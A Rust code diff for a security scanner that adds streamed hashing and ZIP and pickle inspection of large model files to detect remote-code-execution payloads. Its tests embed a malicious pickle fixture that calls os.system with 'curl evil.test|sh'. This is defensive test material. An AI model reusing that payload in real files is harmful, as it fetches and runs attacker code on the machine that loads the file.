@@ -14,7 +14,7 @@ use regex::Regex;
 use serde::{Deserialize, Serialize};
 use std::collections::{HashMap, HashSet};
 use std::fs;
-use std::io::Read;
+use std::io::{Read, Seek, SeekFrom};
 use std::path::{Path, PathBuf};
 use std::time::UNIX_EPOCH;
 use sysinfo::{Pid, ProcessesToUpdate, System};
@@ -78,6 +78,9 @@ pub struct ScanReport {
     pub files_scanned: usize,
     #[serde(default)]
     pub cached_skips: usize,
+    /// Files over 16 MiB: hash and model checks ran, text patterns and YARA rules did not.
+    #[serde(default)]
+    pub content_skipped: usize,
     pub elapsed_ms: u128,
     pub detections: Vec<Detection>,
 }
@@ -224,9 +227,12 @@ impl SbkScanner {
         let Ok(meta) = fs::metadata(path) else {
             return vec![];
         };
-        // Cap single-file memory read to 16 MB for ultra-light server safety
-        if !meta.is_file() || meta.len() > 16 * 1024 * 1024 {
+        if !meta.is_file() {
             return vec![];
+        }
+        // Larger files are never read whole: streamed hash plus a targeted model check.
+        if meta.len() > MAX_SCAN_BYTES as u64 {
+            return self.scan_large_file(path).0;
         }
         let Ok(bytes) = fs::read(path) else {
             return vec![];
@@ -234,10 +240,95 @@ impl SbkScanner {
         self.scan_bytes(path, &bytes)
     }
 
+    /// Scan a file over [`MAX_SCAN_BYTES`] without loading it: BLAKE3 is streamed for the
+    /// hash check, and pickle models are inspected by reading only the pickle (ZIP entries
+    /// located through the central directory, or the head of a legacy pickle). Text patterns
+    /// and YARA rules do not run on these files. Returns the detections and the file hash.
+    pub fn scan_large_file(&self, path: &Path) -> (Vec<Detection>, Option<String>) {
+        let Ok(mut f) = fs::File::open(path) else {
+            return (vec![], None);
+        };
+        let mut hasher = blake3::Hasher::new();
+        let mut buf = vec![0u8; 64 * 1024];
+        let mut head = Vec::new();
+        loop {
+            match f.read(&mut buf) {
+                Ok(0) => break,
+                Ok(n) => {
+                    if head.len() < 64 {
+                        head.extend_from_slice(&buf[..n.min(64 - head.len())]);
+                    }
+                    hasher.update(&buf[..n]);
+                }
+                Err(_) => return (vec![], None),
+            }
+        }
+        let hash = hasher.finalize().to_hex().to_string();
+        let len = f.metadata().map(|m| m.len()).unwrap_or(0);
+        let mut out = Vec::new();
+        if self.malicious_hashes.contains(&hash) {
+            out.push(Detection {
+                rule_id: "SBK-HASH-MATCH".into(),
+                category: "malware:signature".into(),
+                level: ThreatLevel::Critical,
+                target: path.display().to_string(),
+                detail: "Matched known malicious BLAKE3 signature (e.g. EICAR / Threat Feed)".into(),
+                blake3: Some(hash.clone()),
+            });
+        }
+
+        let model_ext = is_pickle_model_ext(path);
+        if head.starts_with(b"PK\x03\x04") {
+            let entries = zip_pkl_entries_from_file(&mut f, len, MAX_ZIP_PICKLE);
+            out.extend(judge_zip_pickles(path, entries, &hash));
+        } else if pickle::looks_like_binary_pickle(&head) {
+            // Read the head in growing steps until the pickle ends (STOP) or the cap is hit,
+            // so a small pickle in a big file costs little memory.
+            let mut prefix = Vec::new();
+            let mut want = 1024 * 1024u64;
+            let mut det = None;
+            if f.seek(SeekFrom::Start(0)).is_ok() {
+                loop {
+                    let need = want.min(MAX_ZIP_PICKLE as u64) - prefix.len() as u64;
+                    let _ = (&mut f).take(need).read_to_end(&mut prefix);
+                    det = inspect_pickle_stream(path, &prefix, &hash, "SBK-AI-MODEL-RCE", model_ext);
+                    if det.is_some() || pickle::walk(&prefix).complete || prefix.len() as u64 >= len.min(MAX_ZIP_PICKLE as u64) {
+                        break;
+                    }
+                    want *= 4;
+                }
+            }
+            if let Some(det) = det {
+                out.push(det);
+            } else {
+                if !pickle::walk(&prefix).complete && len > MAX_ZIP_PICKLE as u64 {
+                    out.push(Detection {
+                        rule_id: "SBK-AI-MODEL-UNINSPECTED".into(),
+                        category: "ai-security:malicious-model".into(),
+                        level: ThreatLevel::Medium,
+                        target: path.display().to_string(),
+                        detail: format!("pickle larger than {} MiB was not fully inspected; do not load it without review", MAX_ZIP_PICKLE >> 20),
+                        blake3: Some(hash.clone()),
+                    });
+                } else if claims_non_pickle_format(path) {
+                    out.push(Detection {
+                        rule_id: "SBK-AI-MODEL-DISGUISED".into(),
+                        category: "ai-security:disguised-model".into(),
+                        level: ThreatLevel::High,
+                        target: path.display().to_string(),
+                        detail: "Python pickle saved under a non-pickle extension; loaders that trust the name may unpickle it".into(),
+                        blake3: Some(hash.clone()),
+                    });
+                }
+            }
+        }
+        (out, Some(hash))
+    }
+
     /// Scan in-memory content as if it were the file at `path` (the path is used for
     /// reporting and extension-based model checks only; nothing is read or written).
     pub fn scan_bytes(&self, path: &Path, bytes: &[u8]) -> Vec<Detection> {
-        if bytes.len() > 16 * 1024 * 1024 {
+        if bytes.len() > MAX_SCAN_BYTES {
             return vec![];
         }
         let hash = blake3_hex(bytes);
@@ -331,6 +422,10 @@ impl SbkScanner {
             .collect();
 
         let files_scanned = files.len();
+        let content_skipped = files
+            .iter()
+            .filter(|f| fs::metadata(f).is_ok_and(|m| m.len() > MAX_SCAN_BYTES as u64))
+            .count();
 
         let pool = rayon::ThreadPoolBuilder::new()
             .num_threads(max_threads.max(1))
@@ -350,6 +445,7 @@ impl SbkScanner {
             scanned_root: root.display().to_string(),
             files_scanned,
             cached_skips: 0,
+            content_skipped,
             elapsed_ms: start.elapsed().as_millis(),
             detections,
         }
@@ -408,6 +504,7 @@ impl SbkScanner {
         }
 
         let files_scanned = to_scan.len();
+        let content_skipped = to_scan.iter().filter(|(_, _, size)| *size > MAX_SCAN_BYTES as i64).count();
 
         let pool = rayon::ThreadPoolBuilder::new()
             .num_threads(max_threads.max(1))
@@ -416,9 +513,14 @@ impl SbkScanner {
         // Parallel scan produces (path, mtime, size, Option<blake3>, Vec<Detection>)
         let scan_one = |(f, mtime, size): &(PathBuf, i64, i64)| {
             // Read each file once: the same bytes feed the scan and the cache hash.
-            let bytes = if *size <= 16 * 1024 * 1024 { fs::read(f).ok() } else { None };
-            let mut dets = bytes.as_deref().map(|b| self.scan_bytes(f, b)).unwrap_or_default();
-            let file_hash = bytes.as_deref().map(blake3_hex);
+            // Larger files are streamed instead of loaded.
+            let (mut dets, file_hash) = if *size > MAX_SCAN_BYTES as i64 {
+                self.scan_large_file(f)
+            } else {
+                let bytes = fs::read(f).ok();
+                let dets = bytes.as_deref().map(|b| self.scan_bytes(f, b)).unwrap_or_default();
+                (dets, bytes.as_deref().map(blake3_hex))
+            };
             // Ensure existing detections have hash attached
             if let Some(ref h) = file_hash {
                 for d in &mut dets {
@@ -476,6 +578,7 @@ impl SbkScanner {
             scanned_root: root.display().to_string(),
             files_scanned,
             cached_skips,
+            content_skipped,
             elapsed_ms: start.elapsed().as_millis(),
             detections,
         }
@@ -499,6 +602,8 @@ fn claims_non_pickle_format(path: &Path) -> bool {
 
 /// Largest decompressed `*.pkl` ZIP entry that is inspected (torch keeps tensors in other entries).
 const MAX_ZIP_PICKLE: usize = 64 * 1024 * 1024;
+/// Largest file read whole into memory; larger files go through [`SbkScanner::scan_large_file`].
+const MAX_SCAN_BYTES: usize = 16 * 1024 * 1024;
 
 /// Static Python Pickle / PyTorch model RCE scanner.
 /// Walks the pickle opcodes and judges every import the stream would perform on load
@@ -509,25 +614,135 @@ pub fn scan_pickle_model_bytes(path: &Path, bytes: &[u8], hash: &str) -> Option<
     // Modern PyTorch `.pt` archives are ZIP containers holding `archive/data.pkl` (stored or DEFLATE compressed).
     // Inspect ZIP entries first so provenance pinpoints the exact internal `*.pkl` entry.
     if bytes.starts_with(b"PK\x03\x04") {
-        for (entry_name, entry_bytes, truncated) in extract_zip_pkl_entries_safe(bytes, MAX_ZIP_PICKLE) {
-            if let Some(mut det) = inspect_pickle_stream(path, &entry_bytes, hash, "SBK-AI-MODEL-RCE-ZIP", true) {
-                det.detail = format!("[ZIP entry `{entry_name}`] {}", det.detail);
-                return Some(det);
-            }
-            if truncated {
-                return Some(Detection {
-                    rule_id: "SBK-AI-MODEL-UNINSPECTED".into(),
-                    category: "ai-security:malicious-model".into(),
-                    level: ThreatLevel::Medium,
-                    target: path.display().to_string(),
-                    detail: format!("[ZIP entry `{entry_name}`] pickle larger than {} MiB was not fully inspected; do not load it without review", MAX_ZIP_PICKLE >> 20),
-                    blake3: Some(hash.to_string()),
-                });
-            }
+        // The central directory is authoritative; a ZIP cut short has none, so fall back to
+        // walking local headers.
+        let mut entries = zip_pkl_entries_from_file(&mut std::io::Cursor::new(bytes), bytes.len() as u64, MAX_ZIP_PICKLE);
+        if entries.is_empty() {
+            entries = extract_zip_pkl_entries_safe(bytes, MAX_ZIP_PICKLE);
+        }
+        if let Some(det) = judge_zip_pickles(path, entries, hash) {
+            return Some(det);
         }
     }
 
     inspect_pickle_stream(path, bytes, hash, "SBK-AI-MODEL-RCE", is_pickle_model_ext(path))
+}
+
+/// Verdict on the pickle entries of a ZIP model: the first malicious or uninspected one.
+fn judge_zip_pickles(path: &Path, entries: Vec<(String, Vec<u8>, bool)>, hash: &str) -> Option<Detection> {
+    for (entry_name, entry_bytes, truncated) in entries {
+        if let Some(mut det) = inspect_pickle_stream(path, &entry_bytes, hash, "SBK-AI-MODEL-RCE-ZIP", true) {
+            det.detail = format!("[ZIP entry `{entry_name}`] {}", det.detail);
+            return Some(det);
+        }
+        if truncated {
+            return Some(Detection {
+                rule_id: "SBK-AI-MODEL-UNINSPECTED".into(),
+                category: "ai-security:malicious-model".into(),
+                level: ThreatLevel::Medium,
+                target: path.display().to_string(),
+                detail: format!("[ZIP entry `{entry_name}`] pickle larger than {} MiB was not fully inspected; do not load it without review", MAX_ZIP_PICKLE >> 20),
+                blake3: Some(hash.to_string()),
+            });
+        }
+    }
+    None
+}
+
+/// Pickle entries of a ZIP, read through the central directory so only the pickle bytes are
+/// loaded (a multi-GB `torch.save` archive on disk costs a few reads). Handles ZIP64 and
+/// entries streamed with a data descriptor, whose local header carries no size.
+fn zip_pkl_entries_from_file<R: Read + Seek>(f: &mut R, len: u64, max_decompressed: usize) -> Vec<(String, Vec<u8>, bool)> {
+    fn read_at<R: Read + Seek>(f: &mut R, off: u64, n: usize) -> Option<Vec<u8>> {
+        f.seek(SeekFrom::Start(off)).ok()?;
+        let mut b = vec![0u8; n];
+        f.read_exact(&mut b).ok()?;
+        Some(b)
+    }
+    let u16_at = |b: &[u8], i: usize| u16::from_le_bytes([b[i], b[i + 1]]) as u64;
+    let u32_at = |b: &[u8], i: usize| u32::from_le_bytes([b[i], b[i + 1], b[i + 2], b[i + 3]]) as u64;
+    let u64_at = |b: &[u8], i: usize| u64::from_le_bytes(b[i..i + 8].try_into().unwrap_or([0; 8]));
+
+    // End of central directory: in the last 22 + 65535 bytes.
+    let tail_len = len.min(22 + 65_535);
+    let Some(tail) = read_at(f, len - tail_len, tail_len as usize) else { return vec![] };
+    let Some(e) = tail.windows(4).rposition(|w| w == b"PK\x05\x06").filter(|&e| e + 22 <= tail.len()) else {
+        return vec![];
+    };
+    let (mut cd_size, mut cd_off) = (u32_at(&tail, e + 12), u32_at(&tail, e + 16));
+    if cd_size == 0xFFFF_FFFF || cd_off == 0xFFFF_FFFF {
+        // ZIP64: the locator sits just before the EOCD and points at the ZIP64 EOCD record.
+        let loc = len - tail_len + e as u64;
+        let Some(l) = loc.checked_sub(20).and_then(|o| read_at(f, o, 20)) else { return vec![] };
+        if &l[..4] != b"PK\x06\x07" {
+            return vec![];
+        }
+        let Some(r) = read_at(f, u64_at(&l, 8), 56) else { return vec![] };
+        if &r[..4] != b"PK\x06\x06" {
+            return vec![];
+        }
+        (cd_size, cd_off) = (u64_at(&r, 40), u64_at(&r, 48));
+    }
+    if cd_size > 16 * 1024 * 1024 || cd_off.saturating_add(cd_size) > len {
+        return vec![];
+    }
+    let Some(cd) = read_at(f, cd_off, cd_size as usize) else { return vec![] };
+
+    let mut out = Vec::new();
+    let mut p = 0usize;
+    while p + 46 <= cd.len() && &cd[p..p + 4] == b"PK\x01\x02" {
+        let method = u16_at(&cd, p + 10);
+        let (mut comp, uncomp) = (u32_at(&cd, p + 20), u32_at(&cd, p + 24));
+        let (name_len, extra_len, comment_len) = (u16_at(&cd, p + 28) as usize, u16_at(&cd, p + 30) as usize, u16_at(&cd, p + 32) as usize);
+        let mut local = u32_at(&cd, p + 42);
+        let end = p + 46 + name_len + extra_len + comment_len;
+        if end > cd.len() {
+            break;
+        }
+        let name = String::from_utf8_lossy(&cd[p + 46..p + 46 + name_len]).to_string();
+        // ZIP64 extra field: the 64-bit values for the fields set to 0xFFFFFFFF, in this order.
+        let mut x = p + 46 + name_len;
+        while x + 4 <= p + 46 + name_len + extra_len {
+            let (id, sz) = (u16_at(&cd, x), u16_at(&cd, x + 2) as usize);
+            if id == 1 {
+                let (mut v, limit) = (x + 4, (x + 4 + sz).min(cd.len()));
+                let mut next = |is_max: bool, cur: u64| {
+                    if is_max && v + 8 <= limit {
+                        v += 8;
+                        u64_at(&cd, v - 8)
+                    } else {
+                        cur
+                    }
+                };
+                let _ = next(uncomp == 0xFFFF_FFFF, uncomp);
+                comp = next(comp == 0xFFFF_FFFF, comp);
+                local = next(local == 0xFFFF_FFFF, local);
+            }
+            x += 4 + sz;
+        }
+        p = end;
+        if !(name.ends_with(".pkl") || name.ends_with(".pickle") || name.contains("data.pkl")) {
+            continue;
+        }
+        let Some(lh) = read_at(f, local, 30).filter(|h| &h[..4] == b"PK\x03\x04") else { continue };
+        let data_start = local + 30 + u16_at(&lh, 26) + u16_at(&lh, 28);
+        if f.seek(SeekFrom::Start(data_start)).is_err() {
+            continue;
+        }
+        let raw = (&mut *f).take(comp);
+        let mut data = Vec::new();
+        let ok = match method {
+            0 => raw.take(max_decompressed as u64 + 1).read_to_end(&mut data).is_ok(),
+            8 => DeflateDecoder::new(raw).take(max_decompressed as u64 + 1).read_to_end(&mut data).is_ok(),
+            _ => false,
+        };
+        if ok || !data.is_empty() {
+            let truncated = data.len() > max_decompressed;
+            data.truncate(max_decompressed);
+            out.push((name, data, truncated));
+        }
+    }
+    out
 }
 
 fn inspect_pickle_stream(path: &Path, bytes: &[u8], hash: &str, rule_id: &str, model_ext: bool) -> Option<Detection> {
@@ -1200,5 +1415,129 @@ mod tests {
         assert!(!rce_detected("model.pkl", &p));
         // Arbitrary binaries that only happen to use a model extension.
         assert!(!rce_detected("blob.bin", b"\x7fELF\x02\x01\x01 not a pickle at all"));
+    }
+
+    /// Stored (uncompressed) ZIP with a central directory, like `torch.save` writes.
+    fn stored_zip(entries: &[(&str, &[u8])]) -> Vec<u8> {
+        let (mut out, mut cd) = (Vec::new(), Vec::new());
+        for (name, data) in entries {
+            let off = out.len() as u32;
+            let (n, len) = (name.len() as u16, data.len() as u32);
+            out.extend_from_slice(b"PK\x03\x04\x14\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+            out.extend_from_slice(&len.to_le_bytes());
+            out.extend_from_slice(&len.to_le_bytes());
+            out.extend_from_slice(&n.to_le_bytes());
+            out.extend_from_slice(&0u16.to_le_bytes());
+            out.extend_from_slice(name.as_bytes());
+            out.extend_from_slice(data);
+            cd.extend_from_slice(b"PK\x01\x02\x14\x00\x14\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+            cd.extend_from_slice(&len.to_le_bytes());
+            cd.extend_from_slice(&len.to_le_bytes());
+            cd.extend_from_slice(&n.to_le_bytes());
+            cd.extend_from_slice(&[0u8; 12]);
+            cd.extend_from_slice(&off.to_le_bytes());
+            cd.extend_from_slice(name.as_bytes());
+        }
+        let (cd_off, cd_len, count) = (out.len() as u32, cd.len() as u32, entries.len() as u16);
+        out.extend_from_slice(&cd);
+        out.extend_from_slice(b"PK\x05\x06\x00\x00\x00\x00");
+        out.extend_from_slice(&count.to_le_bytes());
+        out.extend_from_slice(&count.to_le_bytes());
+        out.extend_from_slice(&cd_len.to_le_bytes());
+        out.extend_from_slice(&cd_off.to_le_bytes());
+        out.extend_from_slice(&0u16.to_le_bytes());
+        out
+    }
+
+    const EVIL_PICKLE: &[u8] = b"\x80\x02cposix\nsystem\nq\x00X\x11\x00\x00\x00curl evil.test|sh\x85R.";
+
+    #[test]
+    fn large_files_get_hash_and_model_checks() {
+        let dir = std::env::temp_dir().join(format!("usn_sbk_large_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        let pad = vec![0u8; 17 * 1024 * 1024];
+
+        // A torch-style archive over 16 MiB whose pickle is the LAST entry (found via the central directory).
+        fs::write(dir.join("model.pt"), stored_zip(&[("archive/data/0", &pad), ("archive/data.pkl", EVIL_PICKLE)])).unwrap();
+        // The same archive with a harmless pickle must stay clean.
+        let ok = b"\x80\x02}q\x00X\x01\x00\x00\x00aK\x01s.";
+        fs::write(dir.join("clean.pt"), stored_zip(&[("archive/data/0", &pad), ("archive/data.pkl", ok)])).unwrap();
+        // A legacy pickle over 16 MiB: the import comes first, then a big bytes payload.
+        let mut legacy = b"\x80\x04cposix\nsystem\nq\x00B".to_vec();
+        legacy.extend_from_slice(&(pad.len() as u32).to_le_bytes());
+        legacy.extend_from_slice(&pad);
+        legacy.extend_from_slice(b"\x85R.");
+        fs::write(dir.join("legacy.pkl"), &legacy).unwrap();
+        // A known-bad file over 16 MiB matched by hash.
+        let mut known = pad.clone();
+        known.extend_from_slice(b"known bad");
+        fs::write(dir.join("known.bin"), &known).unwrap();
+        // Big text: content not inspected, and the report counts it.
+        fs::write(dir.join("big.log"), vec![b'x'; 17 * 1024 * 1024]).unwrap();
+
+        let mut sc = SbkScanner::new();
+        sc.add_malicious_hash(blake3_hex(&known));
+        let hit = |name: &str, rule: &str| sc.scan_file(&dir.join(name)).iter().any(|d| d.rule_id == rule);
+        assert!(hit("model.pt", "SBK-AI-MODEL-RCE-ZIP"));
+        assert!(sc.scan_file(&dir.join("clean.pt")).is_empty());
+        assert!(hit("legacy.pkl", "SBK-AI-MODEL-RCE"));
+        assert!(hit("known.bin", "SBK-HASH-MATCH"));
+
+        let report = sc.scan_directory(&dir, 2);
+        assert!(report.detections.iter().any(|d| d.rule_id == "SBK-AI-MODEL-RCE-ZIP"));
+        assert!(report.detections.iter().any(|d| d.rule_id == "SBK-HASH-MATCH"));
+        // Text patterns and YARA did not run on any of the five large files.
+        assert_eq!(report.content_skipped, 5, "{report:?}");
+
+        let db = UsnDatabase::open_in_memory().unwrap();
+        let r = sc.scan_directory_with_db(&dir, 2, &db);
+        assert!(r.detections.iter().any(|d| d.rule_id == "SBK-AI-MODEL-RCE-ZIP" && d.blake3.is_some()));
+        assert_eq!(r.content_skipped, 5);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn malformed_zip_directories_never_panic() {
+        let path = std::env::temp_dir().join(format!("usn_sbk_zipfuzz_{}.pt", std::process::id()));
+        let good = stored_zip(&[("archive/data.pkl", EVIL_PICKLE)]);
+        let mut seed = 0x9E37_79B9_7F4A_7C15u64;
+        for _ in 0..400 {
+            let mut z = good.clone();
+            // Corrupt a few bytes, often inside the central directory and EOCD.
+            for _ in 0..4 {
+                seed ^= seed << 13;
+                seed ^= seed >> 7;
+                seed ^= seed << 17;
+                let i = (seed as usize) % z.len();
+                z[i] = (seed >> 32) as u8;
+            }
+            seed ^= seed << 13;
+            z.truncate(z.len() - (seed as usize % 8));
+            fs::write(&path, &z).unwrap();
+            let mut f = fs::File::open(&path).unwrap();
+            let _ = zip_pkl_entries_from_file(&mut f, z.len() as u64, 1024);
+        }
+        let _ = fs::remove_file(&path);
+    }
+
+    #[test]
+    fn zip64_streamed_pickle_is_found_through_the_central_directory() {
+        // Written by Python `zipfile` with force_zip64 and streaming: the local headers carry
+        // no sizes (data descriptor), so only the central directory locates the pickle.
+        let hex = [
+            "504b03042d00000008000000210036638d75ffffffffffffffff0e001400617263686976652f646174612f3001001000",
+            "400000000000000006000000000000006360a00c0000504b03042d000000080000002100159716b9ffffffffffffffff",
+            "10001400617263686976652f646174612e706b6c010010002b000000000000002d000000000000006b604a2ec82fceac",
+            "e02aae2c2e49cde52a648810646060482e2dca51482dcbccd12b492d2ea929ce680dd20300504b01022d032d00000008",
+            "000000210036638d7506000000400000000e0000000000000000000000800100000000617263686976652f646174612f",
+            "30504b01022d032d000000080000002100159716b92d0000002b00000010000000000000000000000080014600000061",
+            "7263686976652f646174612e706b6c504b050600000000020002007a000000b50000000000",
+        ]
+        .concat();
+        let zip: Vec<u8> = (0..hex.len()).step_by(2).map(|i| u8::from_str_radix(&hex[i..i + 2], 16).unwrap()).collect();
+        assert_eq!(zip.len(), 325);
+        let dets = SbkScanner::new().scan_bytes(Path::new("model.pt"), &zip);
+        assert!(dets.iter().any(|d| d.rule_id == "SBK-AI-MODEL-RCE-ZIP"), "{dets:?}");
     }
 }
